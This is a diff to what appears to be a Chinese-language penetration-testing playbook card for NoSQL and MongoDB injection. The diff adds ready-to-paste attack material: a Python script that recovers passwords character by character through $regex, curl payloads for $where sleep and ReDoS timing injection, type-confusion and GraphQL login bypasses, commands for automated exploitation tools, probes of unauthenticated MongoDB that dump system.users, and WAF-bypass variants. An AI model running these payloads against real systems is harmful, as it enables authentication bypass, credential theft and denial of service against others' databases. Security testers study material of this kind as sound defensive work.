@@ -34,7 +34,7 @@ version: 1.0.0
 
 关键鉴别：**恒真不等于注入**。只有"操作符版本有数据、字面量版本没数据"才叫注入；两者一致就是被字符串化了。
 
-## 三、可直接粘贴的命令
+## 三、命令（可直接粘贴）
 
 ### 3.0 基线（三次取样，看状态码 + 字节数 + 业务码）
 
@@ -144,6 +144,144 @@ curl -s -m 15 --get --data-urlencode 'mongo=mongodb://<COLLAB>:27017/test' '<TAR
 curl -s -m 15 -X POST '<TARGET>/api/login' -H 'Content-Type: application/json' -d '{"username":{"$regex":"^admin"},"password":{"$ne":1}}' -o runs/$(date +%s)-nosql-login.json -w '%{http_code} %{size_download}\n'
 ```
 
+### 补充：§2 $regex 正则枚举（大写与符号字符集）
+
+`string.ascii_uppercase` 与 `!@#$%^&*` 必须进字符集——很多口令是 `Admin@2024` 这种带符号的，§3.4 的小写+数字集枚举不到：
+
+```python
+import requests, string
+base_url = "<TARGET>/api/login"; headers = {"Content-Type": "application/json"}
+known = ""
+charset = string.ascii_lowercase + string.digits + string.ascii_uppercase + "!@#$%^&*"
+while True:
+    found = False
+    for c in charset:
+        r = requests.post(base_url, json={"username": "admin", "password": {"$regex": f"^{known}{c}"}},
+                          headers=headers, timeout=5)
+        if r.status_code == 200 and "token" in r.text:
+            known += c; print(f"[+] {known}"); found = True; break
+    if not found:
+        print(f"[*] 最终结果: {known}"); break
+```
+
+无 `token` 字段时把 oracle 换成 `len(r.content)`（与"命中基线"字节数比对），或换成 `time_total`。
+
+### 补充：§3 时间盲注（`$where` sleep 与 ReDoS 计时）
+
+```bash
+# 老 mongod（<4.2，未禁 server-side JS）可直接 sleep
+curl -s -X POST '<TARGET>/api/find' -H 'Content-Type: application/json' \
+  -d '{"$where":"if(this.username[0]==\"a\") sleep(2000); return true;"}' -w '\n时间 %{time_total}s\n'
+
+# 布尔型 $where 逐位推进（不解出数据也能确认可控）
+curl -s -X POST '<TARGET>/api/find' -H 'Content-Type: application/json' \
+  -d '{"$where":"this.username.length>3"}' -w '\n%{http_code} %{time_total}s\n'
+
+# ReDoS 计时（新版无 JS 时的替代 oracle）：(a+)+ 类构造对长串执行慢
+curl -s -X POST '<TARGET>/api/search' -H 'Content-Type: application/json' \
+  -d '{"query":{"$regex":"^(a+)+$","$options":"i"}}' -w '\n%{http_code} %{time_total}s\n'
+```
+
+判据与坑：`sleep` 在 4.2+ 静默失效（响应正常但不延），ReDoS 计时会把 mongod CPU 打满（见 §五.7）。三条都跑：路径不存在 / 语法错 / 忙等，用「三版耗时对照」判，而不是单看一次慢。
+
+### 补充：§4 Node.js / Express + Mongoose 类型混淆（含 `$options`）
+
+Mongoose 收到数组会跳过部分类型检查，`$options` 让同一 payload 同时吃大小写：
+
+```bash
+# 数组形态（部分 ORM 版本会合成 $in）
+curl -s -X POST '<TARGET>/api/user/login' -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":["x","y"]}'
+# $regex + $options 组合（express-validator 前置检查后仍可注入的常见形态）
+curl -s -X POST '<TARGET>/api/user/login' -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":{"$regex":".*","$options":"si"}}'
+# 数字/布尔混淆：把"必须等于某值"的校验变成"大于 0 即通过"
+curl -s -X POST '<TARGET>/api/order' -H 'Content-Type: application/json' \
+  -d '{"price":{"$gt":0},"status":{"$ne":"deleted"}}'
+```
+
+判据：`Cast to ObjectId failed` / `BSONTypeError` 出现说明对象真的进了驱动；只是 200 而无差别，按 §二 `unverified`。
+
+### 补充：§5 GraphQL + MongoDB 联合
+
+先 introspection 摸出 filterable 字段（`api-docs-delta` 那张卡给查询），再把操作符塞进 GraphQL 变量——GraphQL 只是传输层，落到 Mongo 的仍是 `$ne`/`$neq`：
+
+```graphql
+# 原生 resolvers 风格（字段名带 $ 前缀）
+{ users(filter: {username: {_ne: null}, password: {_ne: null}}) { id username email role } }
+
+# hasura / prisma 风格
+{ users(where: {password: {_neq: ""}}) { id username token } }
+```
+
+```bash
+curl -s -X POST '<TARGET>/graphql' -H 'Content-Type: application/json' \
+  -d '{"query":"{users(where:{password:{_neq:\"\"}}){id username token}}"}'
+```
+
+判据：一次查询返回多个用户且含 `token`/`email` 才算；只回 `errors` 说明字段名不对，回去看 introspection。
+
+### 补充：§6 Blind NoSQL 自动化工具
+
+```bash
+# NoSQLMap（操作符与布尔盲注自动化）
+git clone https://github.com/codingo/NoSQLMap && python3 NoSQLMap/nosqlmap.py
+
+# nosql-exploitation-framework
+pip install nosqlexploitation
+nosqlexploit -u '<TARGET>/api/login' -p '{"username":"INJECT","password":"test"}' --technique regex --dbname <DB>
+
+# 没有工具时：Burp Intruder 把标记打在 value 上，操作符字典直接喂
+# {"$ne":null} {"$gt":""} {"$exists":true} {"$regex":".*"} {"$in":[true]} {"$nin":[""]}
+```
+
+工具只当"生成候选"，判据仍按 §二 三档（操作符版本有数据、字面量版本没数据）。
+
+### 补充：§7 MongoDB 直连（27017 暴露面）
+
+```bash
+# 确认服务与版本（直连不发注入，属于未授权面）
+nmap -sV --script=mongodb-info -p 27017 <TARGET>
+# mongosh 直连（无鉴权或空口令）
+mongosh --host <TARGET>:27017
+#   show dbs
+#   use admin
+#   db.auth('','')          // 试空口令
+#   db.system.users.find()  // 列用户
+# 自动检测鉴权与弱配置
+pip install mongoaudit && mongoaudit -H <TARGET> -P 27017
+```
+
+判据：`show dbs` 有业务库 = 未授权可读；能 `db.system.users.find()` = 账号面到手。注意这是**未授权访问**（走 `unauth-exploit` 记账），不要与操作符注入混成一条成果。
+
+### 补充：§8 WAF 绕过变体
+
+```json
+// 大小写混合（部分 WAF 只匹配小写操作符）
+{"$Ne": null}
+{"$GT": ""}
+
+// Unicode 转义（\u0024 = $）
+{"\u0024ne": null}
+
+// 拆成白名单内操作符
+{"username": {"$in": ["admin", "root", "superuser"]}}
+
+// 嵌套绕过（用 $not + $size 表达"非空"）
+{"username": {"$not": {"$size": 0}}}
+
+// multipart 分割（把 JSON 片段放进表单字段，绕开 body 正则）
+// Content-Disposition: form-data; name="password"
+// {"$ne":"x"}
+```
+
+```bash
+# multipart 落地写法
+curl -s -X POST '<TARGET>/api/login' -F 'username=admin' -F 'password={"$ne":"x"}'
+```
+
+判据：换变体后仍要过 §二 的「操作符版 vs 字面量版」对照——被 WAF 拦是 `403/拦截页`，不是"注入不成立"。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
@@ -164,6 +302,10 @@ curl -s -m 15 -X POST '<TARGET>/api/login' -H 'Content-Type: application/json' -
 5. **`$where` 不执行就判"没洞"**：mongod 4.2+ 默认禁 server-side JS，`$where` 静默失效；换操作符，不要下"不可注入"的结论。
 6. **`$regex` 被转义**：`^a` 与 `^ad` 都恒不命中时，说明服务端做了 `escape()`；改走 §3.5 的 `$gte/$lt` 字典序。
 7. **生产库上跑重度正则**：ReDoS 会让 mongod CPU 打满、整站 502，反过来把"慢"误读成"通了"；盲注一次只测一个字符并加 `--limit`。
+8. **`$Ne` / `$GT` 大写变体没反应就判"WAF 拦死了"**：驱动只认小写操作符，大写命中不了查询不等于注入不成立；先用原样 `$ne` 过一遍，再判是 WAF 还是驱动。
+9. **GraphQL 只看到 `errors` 就放弃**：字段名必须来自 introspection（`_ne` vs `_neq` vs `neq`），凭猜写查询必报错；先摸 schema 再塞操作符。
+10. **`mongosh` 连上但 `show dbs` 只有 `admin`/`local`**：说明鉴权开着（只回空壳），不是未授权；转凭据面（`credential-attack`）或回注入面，别在这条上继续。
+11. **`$regex` 命中却取不出完整值就判"只能证明存在"**：换字符集（大写/符号）、换 `$options`、换 `$gte/$lt` 字典序三路并联，通常至少一条能逐位推进。
 
 ## 六、清理与留痕
 
@@ -172,6 +314,6 @@ curl -s -m 15 -X POST '<TARGET>/api/login' -H 'Content-Type: application/json' -
 - ES：不要把 `index/_delete_by_query` 用在真实数据上；测试只读。
 - 留痕 `runs/<ts>-nosql-<host>.md`：接口、操作符原文、恒真版与字面量版的 `size_download` 对照、还原出的真实值、`$where` 忙等的三次耗时。
 
-## 七、与相邻卡的分工
+## 七、与相邻卡分工
 
 关系型 SQL 走 `sqli`；Mongo/Redis/ES 的**查询条件注入**由本卡负责；Redis/ES 的**未授权访问**（无凭据直接连）走 `unauth-exploit`；GraphQL 字段与文档枚举走 `api-docs-delta`；前端原型链污染导致的查询污染走 `prototype-pollution`。
